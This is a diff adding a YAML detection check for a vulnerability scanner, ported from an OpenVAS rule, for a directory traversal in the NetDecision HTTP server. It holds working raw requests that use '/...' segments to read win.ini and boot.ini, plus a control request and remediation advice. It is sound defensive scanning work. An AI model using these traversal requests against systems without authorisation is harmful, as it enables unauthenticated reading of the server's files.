@@ -1,0 +1,109 @@
+# NetDecision <= 4.6.1 directory traversal (no CVE)
+#
+# The HTTP server of NetDecision resolves "..." path segments (three dots) as a parent directory, so any file readable
+# by the server account is returned without authentication.
+#
+# Detection (QoD 75, read-only): a verbatim HTTP/1.0 request for /.../ x8 + windows/win.ini (then boot.ini) is sent
+# with tcp_connect, because an HTTP client normalises the path. The reply must be a 200 whose Server header names
+# NetDecision-HTTP-Server and carry the file signature ([fonts] / [extensions] / [boot loader]). A control request
+# for the same path with a random absent file name must not carry a signature, so blanket responders and honeypots
+# are not reported (fail-closed). It also runs on TCP ports 8087 and 8090.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_netdecision_mult_dir_trav_vuln.nasl (GPL-2.0-only)
+# (the NVT body is the source of this check); improvement: absent-file control and boot.ini.
+uid: 672efa9e-1a17-4a39-9a87-8173e37c292e
+name: "NetDecision directory traversal"
+description: |
+  The HTTP server of NetDecision 4.6.1 and earlier resolves three-dot path segments outside its document root, which
+  lets an attacker read any file the server account can read.
+
+  This check sends a raw HTTP/1.0 request made of eight /... segments followed by windows/win.ini (then boot.ini)
+  and reports the server when the reply carries a NetDecision-HTTP-Server Server header and the file content. A
+  control request for a random absent file name must not return a file signature. The requests only read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [netdecision, directory-traversal, windows]
+services: [http, https]
+ports: [8087, 8090]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/"
+  # OpenVAS/Greenbone NASL 2012/gb_netdecision_mult_dir_trav_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /.../.../.../.../.../.../.../.../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: bootini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /.../.../.../.../.../.../.../.../boot.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: bi
+
+  - id: gate
+    action: script
+    code: |
+      let s = |r| if type_of(r.banner) == "string" { r.banner } else { "" };
+      let ok = |r| r.connected && ereg("^HTTP/1[.][01] 200", s.call(r)) && ereg("(?im)^server:\\s*NetDecision-HTTP-Server", s.call(r))
+        && (ereg("\\[(fonts|extensions|mci extensions)\\]", tolower(s.call(r))) || ereg("\\[boot loader\\]", tolower(s.call(r))));
+      #{ ok: ok.call(wi) || ok.call(bi) }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET /.../.../.../.../.../.../.../.../windows/{{g.ctl}}.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { tolower(ctl.banner) } else { "" };
+      #{ ok: m.ok && ctl.connected && b != "" && !ereg("\\[(fonts|extensions|mci extensions|boot loader)\\]", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "NetDecision directory traversal"
+        description: "A request made of /... segments returned a Windows system file (win.ini or boot.ini sections) from a NetDecision HTTP server, while the same request for a random file name did not."
+        remediation: "Upgrade NetDecision to a release that fixes the path handling, or restrict access to the web server."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /.../.../...windows/win.ini on port {{port}} returned a system file; a random file name did not"
+      stop: true
